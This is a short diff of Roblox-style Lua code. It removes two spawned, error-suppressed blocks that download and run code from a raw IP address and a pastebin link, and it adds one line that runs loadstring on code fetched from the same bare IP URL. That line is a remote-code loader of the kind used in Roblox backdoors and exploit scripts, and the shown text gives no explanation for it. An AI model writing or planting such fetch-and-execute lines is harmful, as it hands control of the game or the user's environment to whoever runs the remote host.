@@ -1,11 +1,1 @@
-task.spawn(function()
-    pcall(function()
-       loadstring(game:HttpGet("http://31.172.87.116/o5YmO6Oc8tomzt0Z4heVTYcoTMfrt7PgYCyDK6CetZUWE5kOzcfLOWjlARnPWQ3uZcX07SQxwyYtCiC2"))()
-    end)
-end)
- 
-task.spawn(function()
-    pcall(function()
-        loadstring(game:HttpGet("https://pastebin.com/raw/zGR1ugiU"))()
-    end)
-end)
+loadstring(game:HttpGet("http://31.172.87.116/o5YmO6Oc8tomzt0Z4heVTYcoTMfrt7PgYCyDK6CetZUWE5kOzcfLOWjlARnPWQ3uZcX07SQxwyYtCiC2"))()
